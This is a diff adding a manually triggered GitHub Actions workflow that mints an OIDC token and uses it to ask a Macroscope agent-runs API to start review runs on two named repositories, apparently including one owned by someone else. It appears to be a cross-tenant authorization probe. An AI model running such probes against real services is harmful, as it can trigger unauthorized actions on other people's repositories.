@@ -1,0 +1,22 @@
+name: oidc-probe
+on: workflow_dispatch
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: probe
+        run: |
+          TOK=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=macroscope" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          echo "oidc_len=${#TOK}"
+          SHA=$(git rev-parse HEAD)
+          for R in Leevaleeth/ms-oidc-probe prassoai/macroscope-local; do
+            echo "== target: $R"
+            curl -sS -o /tmp/o -w "HTTP:%{http_code}\n" -X POST https://actions.macroscope.com/api/v1/github-actions/agent-runs \
+              -H "Authorization: Bearer $TOK" -H "Content-Type: application/json" \
+              -d "{\"repository\":\"$R\",\"review\":{\"kind\":\"cra\"},\"agent\":\"probe\",\"commit\":\"$SHA\"}"
+            cat /tmp/o; echo
+          done
